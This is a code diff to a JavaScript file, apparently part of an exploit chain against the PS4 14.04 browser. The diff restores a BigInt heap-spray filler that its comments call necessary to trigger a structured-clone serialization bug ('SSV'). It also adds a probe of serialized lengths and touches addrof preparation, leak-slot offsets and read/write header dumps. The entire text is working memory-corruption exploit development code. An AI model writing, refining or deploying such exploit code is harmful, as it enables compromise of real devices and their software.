@@ -234,7 +234,7 @@ const IDENT_OFFSET = 0x20;
 const LEAK_SLOT_INDEX = 2;
 const LEAK_SLOT_OFFSET = 0x10 + 8 * LEAK_SLOT_INDEX;
 
-const REVISION = "slopkit-core-4";
+const REVISION = "slopkit-core-5";
 const attemptKey = `${REVISION}:attempts`;
 
 const burstKey = `${REVISION}:burst`;
@@ -850,9 +850,13 @@ function buildAndStoreGraph() {
   emit("SSV-BUILD", `k=${K}-n=${DRAIN_COUNT}`);
   fillerGraph = new Array(0xfffd);
   let pos = 0;
-  // BigInt removed: PS4 14.04 structured clone throws on deserialize. Plain object has same heap footprint.
+  // run48: the BigInt is load-bearing on 14.04. Without it the clone comes
+  // back clean (len=65536, duplicate still shared) and the SSV never fires;
+  // with it the state returns len=327681 with the duplicate broken. The
+  // reference file's "clone throws on BigInt" note is wrong for this build.
+  const huge = 1n << 40n;
   for (let b = 0; b < FILLER_BIGINTS; ++b)
-    fillerGraph[pos++] = { __f: b };
+    fillerGraph[pos++] = huge + BigInt(b);
   for (let o = 0; o < FILLER_OBJECTS; ++o) fillerGraph[pos++] = {};
 
   outerGraph = new Array(CONTROL_INDEX + 1);
@@ -889,7 +893,10 @@ function probeSerializedLength(withBigInt) {
     const st = history.state;
     const len = st && typeof st.length === "number" ? st.length : -1;
     const dupEq = st ? st[1] === st[2] : "?";
-    return `len=${len}-dup-eq=${dupEq}-type=${typeof st}`;
+    return (
+      `len=${len}-dup-eq=${dupEq}-type=${typeof st}` +
+      `-array=${Array.isArray(st)}`
+    );
   } catch (e) {
     return `throw=${(e && e.name) || "Error"}`;
   } finally {
@@ -898,6 +905,16 @@ function probeSerializedLength(withBigInt) {
     } catch (e) {}
     root = null;
   }
+}
+
+function probeSerializationOnce() {
+  if (serializeProbed) return;
+  serializeProbed = true;
+  emit(
+    "SERIALIZE-PROBE",
+    `plain=${probeSerializedLength(false)}` +
+      `-bigint=${probeSerializedLength(true)}`,
+  );
 }
 
 function prepareAddrof() {
@@ -1539,6 +1556,7 @@ function reportComposition() {
 
   if (compositionState === 2) {
     emit("NORMAL-CLONE-MISS", "known-reference-returned=true");
+    if (compositionLength !== EXPECTED_LENGTH) probeSerializationOnce();
     scheduleSafeRetry("normal-clone-miss");
     return;
   }
@@ -1561,12 +1579,7 @@ function reportComposition() {
         `-hex=${dumpHex(rwHeader, CELL_BYTES)}`,
     );
     if (compositionLength !== EXPECTED_LENGTH && !serializeProbed) {
-      serializeProbed = true;
-      emit(
-        "SERIALIZE-PROBE",
-        `plain=${probeSerializedLength(false)}` +
-          `-bigint=${probeSerializedLength(true)}`,
-      );
+      probeSerializationOnce();
     }
     if (!retrySafe) failed();
     else
